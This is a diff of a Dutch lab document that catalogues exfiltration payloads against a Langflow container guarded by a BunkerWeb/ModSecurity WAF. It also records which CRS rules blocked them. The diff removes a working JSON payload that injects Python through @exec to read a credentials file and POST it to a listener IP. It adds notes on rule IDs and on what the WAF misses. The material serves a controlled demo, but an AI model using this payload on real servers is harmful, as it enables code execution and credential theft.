@@ -133,26 +133,6 @@ merker. Sterker verhaal, maar niet nodig voor de basisdemo. MITRE: **Exfiltratio
 
 ---
 
-## 5. `exfiltratie-credentials.json` — Exfiltration (vereist seeding, optioneel)
-
-**JSON**
-```json
-{"code":"@exec(\"import urllib.request as u;d=open('/app/secrets/credentials.txt','rb').read();u.urlopen(u.Request('http://172.16.120.136:9000/upload', data=d, method='POST'))\")\ndef f(): pass"}
-```
-
-**Flow:** leest `/app/secrets/credentials.txt` en stuurt het naar de listener.
-Dat bestand moet je eerst **zelf** op de victim plaatsen (nep productie-secrets,
-zie `seed/credentials.txt`):
-```bash
-docker exec langflow-lab mkdir -p /app/secrets
-docker cp credentials.txt langflow-lab:/app/secrets/credentials.txt
-```
-
-**Beperking:** net als de merker plant je dit zelf, dus minder "echt" dan passwd
-of secret_key. Dramatischer qua inhoud, maar extra setup. MITRE: **Exfiltration**.
-
----
-
 ## Overzicht
 
 | Payload | Leest | Al op server? | Fase | Gebruik |
@@ -161,8 +141,14 @@ of secret_key. Dramatischer qua inhoud, maar extra setup. MITRE: **Exfiltration*
 | `exfiltratie-passwd.json` | `/etc/passwd` | ✅ | Exfiltration | **ja (gekozen)** |
 | `exfiltratie.json` | zelfgemaakte merker | ❌ (zelf geplant) | Exfiltration | zwakker |
 | `exfiltratie-serverdata.json` | `secret_key` | ✅ | Exfiltration | optioneel/bonus |
-| `exfiltratie-credentials.json` | nep-credentials | ❌ (seeding nodig) | Exfiltration | optioneel |
 
-**WAF-gedrag (eis 7):** met CRS **aan** worden deze payloads geblokkeerd (HTTP
-403) omdat de CRS letterlijke woorden als `os`/`popen`/`urllib` in de body
-herkent; met CRS **uit** gaan ze door (HTTP 200).
+**WAF-gedrag (eis 7):** in `docker-compose.yml` staan `USE_MODSECURITY` en
+`USE_MODSECURITY_CRS` standaard op `"no"` (WAF uit): de payloads gaan door
+(HTTP 200). Met beide op `"yes"` (WAF aan) worden ze geblokkeerd (HTTP 403).
+
+Bij `exfiltratie-passwd.json` gingen deze CRS-regels af (op de victim:
+`docker logs bunkerweb-lab 2>&1 | grep -oE 'id "[0-9]+"' | sort | uniq -c`):
+`930120` en `932160` (de tekst `/etc/passwd`), `932235` (Unix-commando, waarschijnlijk
+`import`), `933160` (`exec(` als PHP-functie), en `949110` (drempel overschreden,
+de eigenlijke blokkade). Geen enkele regel herkent de code als Python; zie
+`DOCUMENTATIE.md` sectie 7.2.
